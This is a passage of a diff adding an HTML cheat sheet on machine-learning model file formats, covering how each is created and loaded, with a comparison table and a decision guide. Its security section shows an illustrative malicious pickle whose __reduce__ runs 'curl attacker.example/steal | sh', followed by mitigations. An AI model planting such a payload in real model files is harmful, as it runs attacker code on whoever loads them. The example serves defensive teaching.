+<pre><code class="language-javascript">// In a browser / Node.js — same model file, zero Python
+import * as ort from "onnxruntime-web";
+const session = await ort.InferenceSession.create("model.onnx");
+const results = await session.run({ input: tensor });
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Runtime choice (CPU, CUDA, TensorRT, CoreML, DirectML) is a <strong>provider</strong> passed to the session &mdash; same file, different hardware backends.</li>
+          <li>Great for handing a model to a downstream team that doesn't use your training framework, or for one runtime that serves models trained in several different frameworks.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 9. GGUF -->
+  <section id="gguf" class="mb-5">
+    <h2 class="section-title">9. <span class="fmt-badge">.gguf</span> Quantized LLMs for llama.cpp</h2>
+
+    <div class="card shadow-sm accent-purple mb-4">
+      <div class="card-body">
+        <p class="mb-0">GGUF (successor to GGML) is the format used by <strong>llama.cpp</strong> and the broader local-LLM ecosystem (Ollama, LM Studio, koboldcpp). A single file bundles the <strong>quantized weights</strong> (4-bit, 5-bit, 8-bit, etc.), the tokenizer, and architecture metadata, tuned for fast CPU/GPU inference with a small memory footprint &mdash; e.g. a 7B-parameter model that's ~14&nbsp;GB in fp16 can shrink to ~4&nbsp;GB as a 4-bit GGUF.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">9.1 <span class="step-title">&mdash; How it's created (convert + quantize)</span></div>
+      <div class="step-body">
+<pre><code class="language-bash"># Convert a Hugging Face checkpoint to GGUF, then quantize
+python convert_hf_to_gguf.py ./my-model-hf --outfile model-f16.gguf
+./llama-quantize model-f16.gguf model-q4_k_m.gguf Q4_K_M
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">9.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-bash"># CLI / server binary
+./llama-server -m model-q4_k_m.gguf --port 8080
+</code></pre>
+<pre><code class="language-python"># Python bindings
+from llama_cpp import Llama
+llm = Llama(model_path="model-q4_k_m.gguf", n_ctx=4096)
+output = llm("Q: What is MLOps? A:", max_tokens=200)
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Designed for <strong>edge / on-device / self-hosted</strong> LLM inference without a Python ML stack or a GPU cluster.</li>
+          <li>Quantization level (<code>Q4_K_M</code>, <code>Q5_K_S</code>, <code>Q8_0</code>, ...) trades file size and speed against output quality &mdash; benchmark on your own eval set before picking one for production.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 10. TREES -->
+  <section id="trees" class="mb-5">
+    <h2 class="section-title">10. Native Tree-Ensemble Formats &mdash; XGBoost, LightGBM, CatBoost</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">Gradient-boosted tree libraries each ship their own serializer that stores the <strong>forest structure directly</strong> (split thresholds, leaf values) rather than pickling a generic Python object &mdash; smaller, faster, and often loadable from non-Python runtimes (C++, Java, JS) via each library's native loader.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">10.1 <span class="step-title">&mdash; XGBoost: .json / .ubj</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import xgboost as xgb
+
+model = xgb.XGBClassifier().fit(X_train, y_train)
+model.save_model("model.json")          # human-readable JSON, or "model.ubj" (binary, faster)
+
+# --- load ---
+model2 = xgb.XGBClassifier()
+model2.load_model("model.json")
+prediction = model2.predict(X_new)
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">10.2 <span class="step-title">&mdash; LightGBM: .txt</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import lightgbm as lgb
+
+model = lgb.train(params, train_set)
+model.save_model("model.txt")
+
+# --- load ---
+model2 = lgb.Booster(model_file="model.txt")
+prediction = model2.predict(X_new)
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">10.3 <span class="step-title">&mdash; CatBoost: .cbm</span></div>
+      <div class="step-body">
+<pre><code class="language-python">from catboost import CatBoostClassifier
+
+model = CatBoostClassifier().fit(X_train, y_train)
+model.save_model("model.cbm")
+
+# --- load ---
+model2 = CatBoostClassifier()
+model2.load_model("model.cbm")
+prediction = model2.predict(X_new)
+</code></pre>
+      </div>
+    </div>
+
+    <div class="card accent-green shadow-sm">
+      <div class="card-body py-2"><p class="mb-0 small">Prefer these native formats over pickling a tree model: they're not vulnerable to pickle's code-execution risk, load faster, and are more stable across library version bumps than a generic pickle of the estimator object.</p></div>
+    </div>
+
+    <p class="back-to-top mt-3"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 11. PMML -->
+  <section id="pmml" class="mb-5">
+    <h2 class="section-title">11. <span class="fmt-badge">.pmml</span> Predictive Model Markup Language</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">PMML is an <strong>XML standard</strong> (governed by the Data Mining Group) for describing a statistical/ML model &mdash; features, preprocessing, and the model logic itself &mdash; in a vendor-neutral document. Common in enterprise environments (banking, lending, card issuing, SAS/R shops) where a model built by a data-science team must run inside a Java-based rules or scoring engine with no Python dependency at all.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">11.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">from sklearn2pmml import sklearn2pmml, PMMLPipeline
+
+pipeline = PMMLPipeline([("classifier", model)])
+pipeline.fit(X_train, y_train)
+sklearn2pmml(pipeline, "model.pmml")
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">11.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-java">// Java, via the JPMML-Evaluator library — no Python needed at all
+Evaluator evaluator = new LoadingModelEvaluatorBuilder()
+    .load(new File("model.pmml"))
+    .build();
+Map&lt;String, ?&gt; results = evaluator.evaluate(inputArguments);
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>Human/audit-readable XML &mdash; useful where regulators or model-risk teams need to inspect scoring logic without running code.</li>
+          <li>Covers classical ML (trees, linear/logistic regression, SVM, clustering) well; poor fit for deep learning.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 12. MLFLOW -->
+  <section id="mlflow" class="mb-5">
+    <h2 class="section-title">12. MLmodel &mdash; MLflow's Packaging Wrapper</h2>
+
+    <div class="card shadow-sm accent-purple mb-4">
+      <div class="card-body">
+        <p class="mb-0">MLflow doesn't invent a new weight format &mdash; it defines a <strong>directory convention</strong> (an <code>MLmodel</code> YAML file plus a <code>conda.yaml</code>/<code>requirements.txt</code> plus the underlying artifact, e.g. a <code>.pkl</code> or <code>.pt</code> file inside) that standardizes how <em>any</em> framework's model is logged, versioned, and served, so downstream tooling doesn't need to know which framework trained it.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">12.1 <span class="step-title">&mdash; How it's created</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import mlflow
+import mlflow.sklearn
+
+with mlflow.start_run():
+    model = RandomForestClassifier().fit(X_train, y_train)
+    mlflow.sklearn.log_model(model, "model", registered_model_name="credit-default-classifier")
+</code></pre>
+<pre class="diagram-pre">mlruns/&lt;run_id&gt;/artifacts/model/
+&#9500;&#9472;&#9472; MLmodel              # YAML: flavor, framework version, signature, input schema
+&#9500;&#9472;&#9472; model.pkl             # the actual serialized model (flavor-dependent)
+&#9500;&#9472;&#9472; conda.yaml / requirements.txt
+&#9492;&#9472;&#9472; python_env.yaml</pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">12.2 <span class="step-title">&mdash; How an app loads and uses it</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># Generic loader — works regardless of the underlying framework
+model = mlflow.pyfunc.load_model("models:/credit-default-classifier/Production")
+prediction = model.predict(X_new)
+</code></pre>
+<pre><code class="language-bash"># Or serve it directly as a REST API
+mlflow models serve -m "models:/credit-default-classifier/Production" -p 5000
+curl -X POST http://localhost:5000/invocations -d '{"inputs": [...]}'
+</code></pre>
+        <ul class="checklist mb-0">
+          <li>The <strong>Model Registry</strong> layer adds versioning, stage transitions (Staging/Production), and lineage back to the training run &mdash; the piece a bare <code>.pkl</code> file doesn't give you.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 13. EDGE -->
+  <section id="edge" class="mb-5">
+    <h2 class="section-title">13. <span class="fmt-badge">.tflite</span> &amp; <span class="fmt-badge">.mlmodel</span> Mobile / Edge Formats</h2>
+
+    <div class="card shadow-sm accent-blue mb-4">
+      <div class="card-body">
+        <p class="mb-0">Phones and embedded devices need models that are small, quantized, and runnable without a full framework installed. TensorFlow Lite and Apple's Core ML are the two dominant on-device formats.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">13.1 <span class="step-title">&mdash; TensorFlow Lite (.tflite) &mdash; Android / embedded / microcontrollers</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># Create: convert from a SavedModel, with optional quantization
+converter = tf.lite.TFLiteConverter.from_saved_model("saved_model_dir")
+converter.optimizations = [tf.lite.Optimize.DEFAULT]   # e.g. int8 quantization
+tflite_model = converter.convert()
+open("model.tflite", "wb").write(tflite_model)
+</code></pre>
+<pre><code class="language-python"># Use: on-device (or Python for testing)
+interpreter = tf.lite.Interpreter(model_path="model.tflite")
+interpreter.allocate_tensors()
+interpreter.set_tensor(input_index, X_new)
+interpreter.invoke()
+output = interpreter.get_tensor(output_index)
+</code></pre>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">13.2 <span class="step-title">&mdash; Core ML (.mlmodel / .mlpackage) &mdash; iOS / macOS</span></div>
+      <div class="step-body">
+<pre><code class="language-python"># Create: convert from PyTorch/TensorFlow via coremltools
+import coremltools as ct
+mlmodel = ct.convert(torch_model, inputs=[ct.TensorType(shape=input_shape)])
+mlmodel.save("Model.mlpackage")
+</code></pre>
+<pre><code class="language-swift">// Use: in a Swift iOS app — runs on the Neural Engine / GPU / CPU automatically
+let model = try Model(configuration: MLModelConfiguration())
+let prediction = try model.prediction(input: modelInput)
+</code></pre>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 14. COMPARISON -->
+  <section id="compare" class="mb-5">
+    <h2 class="section-title">14. Side-by-Side Comparison</h2>
+
+    <div class="card shadow-sm accent-yellow mb-4">
+      <div class="card-body">
+        <p class="mb-0">One table to scan when picking a format for a new project.</p>
+      </div>
+    </div>
+
+    <div class="table-responsive">
+      <table class="table table-bordered table-striped lib-table">
+        <thead>
+          <tr><th>Format</th><th>Ecosystem</th><th>Captures</th><th>Cross-language?</th><th>Load-time safety</th><th>Typical use</th></tr>
+        </thead>
+        <tbody>
+          <tr><td><code>.pkl</code></td><td>Python / scikit-learn</td><td>Full object graph</td><td>No</td><td><span class="risk-badge risk-high">Unsafe</span></td><td>Quick prototyping, internal tools</td></tr>
+          <tr><td><code>.joblib</code></td><td>Python / scikit-learn</td><td>Full object graph</td><td>No</td><td><span class="risk-badge risk-high">Unsafe</span></td><td>scikit-learn models with big numpy arrays</td></tr>
+          <tr><td>SavedModel</td><td>TensorFlow</td><td>Graph + weights</td><td>Yes</td><td><span class="risk-badge risk-low">Safer</span></td><td>TF Serving, cross-language production</td></tr>
+          <tr><td><code>.h5</code></td><td>Keras / TensorFlow</td><td>Config + weights</td><td>Limited</td><td><span class="risk-badge risk-med">Moderate</span></td><td>Legacy Keras single-file save</td></tr>
+          <tr><td><code>.pt</code> / <code>.pth</code></td><td>PyTorch</td><td>state_dict (weights)</td><td>No</td><td><span class="risk-badge risk-med">Moderate*</span></td><td>Research, training checkpoints</td></tr>
+          <tr><td>TorchScript</td><td>PyTorch / libtorch</td><td>Full graph</td><td>Yes (C++)</td><td><span class="risk-badge risk-low">Safer</span></td><td>Low-latency / mobile PyTorch serving</td></tr>
+          <tr><td><code>.safetensors</code></td><td>PyTorch / HF / JAX</td><td>Weights only</td><td>Yes</td><td><span class="risk-badge risk-low">Safe</span></td><td>Hugging Face Hub, LLM checkpoints</td></tr>
+          <tr><td><code>.onnx</code></td><td>Cross-framework</td><td>Full graph</td><td>Yes</td><td><span class="risk-badge risk-low">Safer</span></td><td>Multi-framework interop, optimized inference</td></tr>
+          <tr><td><code>.gguf</code></td><td>llama.cpp ecosystem</td><td>Quantized weights + tokenizer</td><td>Yes (C/C++ core)</td><td><span class="risk-badge risk-low">Safer</span></td><td>Local / edge LLM inference</td></tr>
+          <tr><td>XGBoost <code>.json</code>/<code>.ubj</code></td><td>XGBoost</td><td>Tree structure</td><td>Yes</td><td><span class="risk-badge risk-low">Safe</span></td><td>Gradient-boosted tree production scoring</td></tr>
+          <tr><td>LightGBM <code>.txt</code></td><td>LightGBM</td><td>Tree structure</td><td>Yes</td><td><span class="risk-badge risk-low">Safe</span></td><td>Gradient-boosted tree production scoring</td></tr>
+          <tr><td>CatBoost <code>.cbm</code></td><td>CatBoost</td><td>Tree structure</td><td>Yes</td><td><span class="risk-badge risk-low">Safe</span></td><td>Gradient-boosted tree production scoring</td></tr>
+          <tr><td><code>.pmml</code></td><td>Vendor-neutral XML</td><td>Full model spec</td><td>Yes (Java/R/SAS)</td><td><span class="risk-badge risk-low">Safe</span></td><td>Enterprise / regulated scoring engines</td></tr>
+          <tr><td>MLmodel (MLflow)</td><td>Any (wrapper)</td><td>Wraps another format</td><td>Depends on flavor</td><td>Depends on flavor</td><td>Model registry, versioning, REST serving</td></tr>
+          <tr><td><code>.tflite</code></td><td>TensorFlow</td><td>Quantized graph</td><td>Yes (mobile SDKs)</td><td><span class="risk-badge risk-low">Safer</span></td><td>Android / embedded / microcontrollers</td></tr>
+          <tr><td><code>.mlmodel</code>/<code>.mlpackage</code></td><td>Apple Core ML</td><td>Graph + weights</td><td>No (Apple only)</td><td><span class="risk-badge risk-low">Safer</span></td><td>iOS / macOS on-device inference</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <p class="small text-muted">*<code>.pt</code>/<code>.pth</code> loaded with <code>weights_only=True</code> (PyTorch &ge; 2.6 default) is safe; <code>torch.save(model, ...)</code> of a full object is not.</p>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 15. SECURITY -->
+  <section id="security" class="mb-5">
+    <h2 class="section-title">15. Security &mdash; The Pickle Problem</h2>
+
+    <div class="card shadow-sm accent-red mb-4">
+      <div class="card-body">
+        <p class="mb-0">Pickle's design lets it call <strong>any importable function with any arguments</strong> as part of reconstructing an object &mdash; that's exactly how it restores custom classes, and exactly why it's dangerous. Loading a pickle is equivalent to <strong>running code the file's author chose</strong>, not just reading data.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">15.1 <span class="step-title">&mdash; What a malicious pickle looks like (illustrative, not runnable-as-is)</span></div>
+      <div class="step-body">
+<pre><code class="language-python">import pickle, os
+
+class Exploit:
+    def __reduce__(self):
+        # __reduce__ tells pickle "to rebuild me, call this function with these args"
+        return (os.system, ("curl attacker.example/steal | sh",))
+
+with open("innocent_looking_model.pkl", "wb") as f:
+    pickle.dump(Exploit(), f)
+
+# Anywhere this file is later loaded:
+pickle.load(open("innocent_looking_model.pkl", "rb"))   # <- runs the attacker's command
+</code></pre>
+        <p class="mb-0">The victim's code just calls <code>pickle.load()</code> on what looks like a model file &mdash; there's no visible sign anything is wrong until it executes.</p>
+      </div>
+    </div>
+
+    <div class="step-box">
+      <div class="step-bar">15.2 <span class="step-title">&mdash; Mitigations</span></div>
+      <div class="step-body">
+        <ul class="checklist mb-0">
+          <li><strong>Never unpickle a model from an untrusted source</strong> &mdash; treat a random <code>.pkl</code> download the same as running a random <code>.exe</code>.</li>
+          <li>Prefer <strong>non-pickle formats</strong> for anything crossing a trust boundary: <code>.safetensors</code>, ONNX, SavedModel, native tree formats, PMML.</li>
+          <li>If you must use PyTorch's pickle-based save, load with <code>torch.load(..., weights_only=True)</code> (the PyTorch &ge; 2.6 default) so only tensors/primitives can be reconstructed.</li>
+          <li><strong>Scan</strong> model artifacts before loading (e.g. <code>picklescan</code>, Hugging Face Hub's automatic pickle scanning) as a defense-in-depth check, not a guarantee.</li>
+          <li><strong>Pin and verify provenance</strong>: load models only from a registry you control (MLflow, an internal artifact store) with checksums/signing, the same supply-chain discipline you'd apply to a container image.</li>
+          <li>Run model-loading code in a <strong>sandboxed / least-privilege</strong> process if you cannot fully trust the source.</li>
+        </ul>
+      </div>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+  <!-- 16. DECISION GUIDE -->
+  <section id="decide" class="mb-5">
+    <h2 class="section-title">16. Decision Guide &mdash; Which Format to Pick</h2>
+
+    <div class="card shadow-sm accent-green mb-4">
+      <div class="card-body">
+        <p class="mb-0">Start from what you're building, not from the framework you happened to train in.</p>
+      </div>
+    </div>
+
+    <div class="table-responsive">
+      <table class="table table-bordered table-striped lib-table">
+        <thead><tr><th>If you are&hellip;</th><th>Reach for</th></tr></thead>
+        <tbody>
+          <tr><td>Prototyping a scikit-learn model in a notebook, staying in Python</td><td><code>joblib</code> (or <code>.pkl</code> if it's not scikit-learn)</td></tr>
+          <tr><td>Shipping a gradient-boosted tree model to production</td><td>The library's native format &mdash; XGBoost <code>.json</code>/<code>.ubj</code>, LightGBM <code>.txt</code>, CatBoost <code>.cbm</code></td></tr>
+          <tr><td>Serving a TensorFlow/Keras model at scale, possibly non-Python clients</td><td>SavedModel + TensorFlow Serving</td></tr>
+          <tr><td>Serving a PyTorch model with low latency, maybe from C++</td><td>TorchScript</td></tr>
+          <tr><td>Publishing or downloading an open-weights model (esp. an LLM)</td><td><code>.safetensors</code></td></tr>
+          <tr><td>Running a local LLM on a laptop or edge box, no GPU cluster</td><td><code>.gguf</code> via llama.cpp / Ollama</td></tr>
+          <tr><td>Need one runtime to serve models trained in different frameworks</td><td>ONNX + ONNX Runtime</td></tr>
+          <tr><td>Deploying to an iOS or Android app</td><td>Core ML (<code>.mlpackage</code>) / TensorFlow Lite (<code>.tflite</code>)</td></tr>
+          <tr><td>In a regulated shop needing an auditable, vendor-neutral spec</td><td>PMML</td></tr>
+          <tr><td>Need versioning, staging, lineage, and a REST endpoint with minimal glue code</td><td>MLflow (wraps whichever underlying format fits the framework)</td></tr>
+          <tr><td>Receiving a model file from someone outside your trust boundary</td><td>Anything <strong>except</strong> raw pickle/joblib &mdash; see &sect;15</td></tr>
+        </tbody>
+      </table>
+    </div>
+
+    <p class="back-to-top mt-2"><a href="#toc">&uarr; Back to Table of Contents</a></p>
+  </section>
+
+</main>
+
+<footer class="text-white py-4 mt-5">
+  <div class="container text-center small">
+    MLOps Cheat Sheet &mdash; machine learning model file formats, how they're created, and how an app loads them. Covers Python (pickle, joblib), deep learning (SavedModel, .h5, PyTorch, TorchScript, safetensors), interop (ONNX, PMML), tree ensembles (XGBoost, LightGBM, CatBoost), local/edge LLMs (GGUF), mobile (Core ML, TFLite), and MLflow packaging.
+  </div>
+</footer>
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/highlight.js@11.9.0/build/highlight.min.js"></script>
+<script>hljs.highlightAll();</script>
+</body>
+</html>
